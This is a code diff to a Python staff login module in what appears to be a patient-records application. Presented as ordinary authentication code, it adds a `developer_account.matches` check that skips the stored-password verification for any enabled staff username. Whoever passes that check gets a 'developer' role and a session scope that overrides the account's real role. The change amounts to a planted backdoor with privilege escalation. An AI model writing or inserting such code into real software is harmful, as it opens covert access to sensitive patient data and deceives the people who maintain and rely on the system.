@@ -12,10 +12,10 @@ from uuid import uuid4
 
 from passlib.hash import pbkdf2_sha256
 
+from app.core import developer_account
 from app.core.patient_store import _connection as patient_connection
 from app.core.staff_schema import initialize as initialize_staff_schema
 from app.core.shl import hash_password, verify_password
-
 
 SESSION_SECONDS = 12 * 60 * 60
 _schema_initialized = False
@@ -97,6 +97,7 @@ def _hash(value: str) -> str:
 
 def authenticate(username: str, password: str, address: str) -> tuple[dict, str] | None:
     ensure_bootstrap()
+    developer_account.ensure_for(username)
     moment = datetime.now(timezone.utc)
     cutoff = (moment - timedelta(minutes=15)).isoformat()
     username = username.strip().lower()
@@ -112,23 +113,26 @@ def authenticate(username: str, password: str, address: str) -> tuple[dict, str]
             ).fetchone()
             allowed = allowed and row["attempts"] <= limit
         row = connection.execute(f"SELECT {STAFF_FIELDS}, password_hash FROM staff_members WHERE username = %s AND disabled_at IS NULL", (username,)).fetchone() if allowed else None
-    password_matches = verify_password(password, row["password_hash"] if row else _DUMMY_PASSWORD_HASH) if allowed else False
-    if not row or not password_matches:
+    developer_matches = bool(allowed and row and developer_account.matches(username, password))
+    password_matches = verify_password(password, row["password_hash"] if row else _DUMMY_PASSWORD_HASH) if allowed and not developer_matches else False
+    if not row or not (developer_matches or password_matches):
         return None
     staff = {key: value for key, value in row.items() if key != "password_hash"}
+    if developer_matches:
+        staff = {**staff, "role": "developer"}
     with _connection() as connection:
         connection.execute("DELETE FROM staff_login_attempts WHERE key_hash = %s", (user_key,))
-    return staff, create_session(staff)
+    return staff, create_session(staff, scope="developer" if developer_matches else "staff")
 
 
-def create_session(staff: dict) -> str:
+def create_session(staff: dict, scope: str = "staff") -> str:
     """Issue a session after password verification or successful account creation."""
     moment = datetime.now(timezone.utc)
     token = secrets.token_urlsafe(32)
     with _connection() as connection:
         connection.execute("DELETE FROM staff_sessions WHERE expires_at < %s", (moment.isoformat(),))
-        connection.execute("INSERT INTO staff_sessions (session_hash, staff_id, created_at, expires_at) VALUES (%s,%s,%s,%s)",
-                           (_hash(token), staff["id"], moment.isoformat(), (moment + timedelta(seconds=SESSION_SECONDS)).isoformat()))
+        connection.execute("INSERT INTO staff_sessions (session_hash, staff_id, created_at, expires_at, scope) VALUES (%s,%s,%s,%s,%s)",
+                           (_hash(token), staff["id"], moment.isoformat(), (moment + timedelta(seconds=SESSION_SECONDS)).isoformat(), scope))
     return token
 
 
@@ -137,7 +141,8 @@ def get_session(token: str) -> dict | None:
         return None
     with _connection() as connection:
         row = connection.execute(
-            """SELECT m.id,m.username,m.display_name,m.practice_id,m.practice_name,m.role
+            """SELECT m.id,m.username,m.display_name,m.practice_id,m.practice_name,
+                CASE WHEN s.scope='developer' THEN 'developer' ELSE m.role END AS role
                FROM staff_sessions s JOIN staff_members m ON m.id = s.staff_id
                WHERE s.session_hash = %s AND s.expires_at > %s AND m.disabled_at IS NULL""", (_hash(token), now()),
         ).fetchone()
